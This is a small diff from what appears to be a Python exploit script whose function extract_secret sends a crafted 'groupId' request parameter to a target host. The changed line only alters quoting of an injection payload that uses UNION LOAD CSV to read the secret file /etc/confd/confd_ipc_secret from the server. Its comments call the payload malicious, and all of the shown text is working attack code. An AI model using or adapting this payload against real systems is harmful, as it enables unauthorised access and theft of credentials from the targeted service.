@@ -22,7 +22,7 @@ def extract_secret(host, port=443, use_https=True):
     
     # Craft the malicious groupId parameter
     # This uses UNION LOAD CSV to read the secret file
-    payload = "test'<>\"test\\")+RETURN+n+UNION+LOAD+CSV+FROM+\"file:///etc/confd/confd_ipc_secret\"+AS+n+RETURN+n+//+'"
+    payload = 'test\'<>"test\\")+RETURN+n+UNION+LOAD+CSV+FROM+"file:///etc/confd/confd_ipc_secret"+AS+n+RETURN+n+//+\''
     
     params = urllib.parse.urlencode({"groupId": payload})
     full_url = f"{url}?{params}"
